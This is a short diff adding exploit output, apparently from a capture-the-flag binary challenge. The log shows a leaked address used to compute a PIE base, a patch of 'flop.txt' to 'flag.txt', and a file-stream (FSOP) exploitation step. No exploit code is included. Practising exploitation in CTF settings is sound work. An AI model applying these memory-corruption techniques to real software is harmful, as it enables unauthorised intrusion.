@@ -1,0 +1,7 @@
+Here is a gift (stdin): 0x5a1f8c359030
+Enter input: [+] gift = 0x5a1f8c359030
+[+] PIE base = 0x5a1f8c355000
+[+] before: b'flop.txt'
+[+] patching flop.txt -> flag.txt
+[+] after: None
+[+] triggering FSOP
